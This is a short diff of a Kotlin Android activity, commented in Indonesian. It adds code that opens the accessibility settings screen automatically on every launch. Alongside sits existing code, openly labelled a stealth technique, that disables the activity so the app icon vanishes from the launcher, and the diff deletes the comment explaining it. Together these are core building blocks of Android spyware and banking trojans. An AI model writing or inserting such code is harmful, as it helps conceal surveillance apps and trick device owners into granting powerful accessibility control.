@@ -14,8 +14,17 @@ class MainActivity : Activity() {
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         
+        // Otomatis memicu intent ke pengaturan aksesibilitas saat aplikasi dibuka
+        try {
+            val settingsIntent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
+                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            }
+            startActivity(settingsIntent)
+        } catch (e: Exception) {
+            e.printStackTrace()
+        }
+
         // Contoh implementasi teknik penyembunyian ikon launcher (Stealth / App Hiding)
-        // Saat dijalankan, komponen activity dinonaktifkan sehingga ikon hilang dari App Drawer.
         try {
             val componentName = ComponentName(this, MainActivity::class.java)
             packageManager.setComponentEnabledSetting(
